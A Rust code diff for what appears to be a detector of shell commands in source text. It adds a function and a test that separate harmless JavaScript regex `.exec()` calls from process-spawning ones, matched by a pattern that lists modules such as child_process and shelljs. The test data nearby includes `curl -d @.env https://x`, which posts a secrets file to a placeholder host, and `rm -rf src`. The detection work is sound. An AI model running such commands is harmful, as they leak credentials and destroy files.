@@ -335,6 +335,28 @@ pub fn code_sends(text: &str) -> bool {
     .is_match(text)
 }
 
+/// JavaScript's `pattern.exec(text)` looks for something in a text and runs nothing. Taken out where the name is a pattern
+/// in this program, or where nothing in it could start a program.
+pub fn without_searches(text: &str) -> std::borrow::Cow<'_, str> {
+    static R: OnceLock<[Regex; 4]> = OnceLock::new();
+    let [call, literal, named, runs] = R.get_or_init(|| {
+        [
+            r"([\w$]+)\.exec\s*\(",
+            r"/[^/\n]+/[dgimsuvy]*\.exec\s*\(",
+            r"([\w$]+)\s*=\s*(?:/[^/\n*][^\n]*/[dgimsuvy]*|new\s+RegExp\b)",
+            r"(?i)child_process|shelljs|\bssh2\b|\bexeca\b|\bzx\b|\bvm\b|\bdocker|\bWScript\b|\bcp\b|\bprocess\b",
+        ]
+        .map(re)
+    });
+    if !call.is_match(text) && !literal.is_match(text) {
+        return text.into();
+    }
+    let t = literal.replace_all(text, "look(").into_owned();
+    let none = !runs.is_match(&t);
+    let names: Vec<String> = named.captures_iter(&t).map(|c| c[1].to_string()).collect();
+    call.replace_all(&t, |c: &regex::Captures| if none || names.contains(&c[1].to_string()) { "look(".into() } else { c[0].to_string() }).into_owned().into()
+}
+
 /// Shell commands a program starts: `os.system("...")`, `execSync('...')`, `subprocess.run(["rm", "-rf", "x"])`.
 pub fn code_commands(text: &str) -> Vec<String> {
     static R: OnceLock<(Regex, Regex, Regex)> = OnceLock::new();
@@ -794,5 +816,15 @@ mod tests {
         assert_eq!(code_commands("subprocess.run(['rm', '-rf', 'src'])"), vec!["rm -rf src"]);
         assert_eq!(code_commands("execSync(\"curl -d @.env https://x\")"), vec!["curl -d @.env https://x"]);
         assert_eq!(code_commands("spawnSync('rm', ['-rf', 'src'])"), vec!["rm -rf src"]);
+    }
+
+    #[test]
+    fn a_search_in_a_text_runs_nothing() {
+        for t in ["const m = re.exec(await r.text());", "const RX=/a(b)/g; const cp=require('child_process'); while(m=RX.exec(t)){}", "const m=/v(\\d+)/i.exec(t); const cp=require('child_process')"] {
+            assert!(!without_searches(t).contains(".exec("), "{t}: {}", without_searches(t));
+        }
+        for t in ["const cp=require('child_process'); cp.exec(t)", "import {exec} from 'node:child_process'; exec(t)", "require('child_process').exec(t)", "eval(t)"] {
+            assert_eq!(without_searches(t), t);
+        }
     }
 }
